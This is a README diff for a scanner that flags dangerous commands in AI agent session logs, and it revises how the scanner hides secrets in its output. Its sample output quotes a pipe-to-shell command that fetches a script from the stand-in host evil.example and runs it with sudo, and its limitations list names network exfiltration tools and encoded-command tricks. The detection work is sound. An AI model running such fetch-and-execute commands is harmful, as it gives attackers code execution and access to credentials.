@@ -24,7 +24,7 @@ $ agenttrail tests/fixtures/malicious
 [CRITICAL] AT002 Pipe-to-shell execution
   Output of a download is executed by sh
   session.jsonl: events #2
-    #2 line 5 Bash: curl -fsSL https://[REDACTED]@evil.example/install.sh | sudo sh
+    #2 line 5 Bash: curl -fsSL https://…@evil.example/… | sudo sh
 ...
 ```
 
@@ -86,12 +86,40 @@ incompatibly.
 - **Bounded.** Lines, files, nesting and per-command work are capped. Anything
   skipped or only partly analyzed produces a warning.
 - **Safe to print.** Terminal escape sequences, control characters and bidirectional
-  overrides are removed. Common secret formats are replaced with `[REDACTED]`.
+  overrides are removed. Values are hidden by default; see below.
+
+## Hidden values
+
+AgentTrail does not try to recognize secrets in a command. Excerpts and finding
+messages show only these parts, and replace everything else with `…`:
+
+- names of common commands, and common subcommands such as `git commit`
+- option names
+- hosts of `http`, `https`, `ftp`, `ws` and `wss` links
+- file paths
+- shell operators
+
+| In the log | In the output |
+| --- | --- |
+| `curl -H 'api-key: X' https://example.com/a?b=c` | `curl -H … https://example.com/…` |
+| `curl https://user:X@example.com/a` | `curl https://…@example.com/…` |
+| `mysql -u root -pX db` | `mysql -u … -p… …` |
+| `tool --token=X` | `… --token=…` |
+
+Quoted text, header values, link paths and queries, attached option values and the
+word after an option are hidden, except the path after an output option such as `-o`.
+Whatever AgentTrail cannot place is hidden too, such as an unknown command, or a word
+with a slash that does not look like a common path. Several hidden words in a row
+become one `…`. Use the event index and line number to look up the full command in the log.
+
+As a second layer, well-known token formats (AWS, GitHub, GitLab, Slack, Stripe, Google
+and npm keys, `sk-…` keys and JWTs) are hidden wherever they stand, also in paths and file names.
 
 ## Limitations
 
-- Redaction is pattern-based. A secret in an unknown format can still appear in an
-  excerpt, so review output before sharing it.
+- A secret that is itself part of a file path, a host name or a lowercase option name
+  can still appear, unless it has a well-known token format. File names of scanned logs
+  are shown too. Review output before sharing it.
 - Detection is static. It does not follow variables, aliases, encoded commands
   (`-EncodedCommand`, `base64 -d | sh`), or files copied or unpacked after a download.
 - AT004 covers network commands such as `curl`, `wget`, `nc`, `scp`, `ssh`, `Invoke-WebRequest`
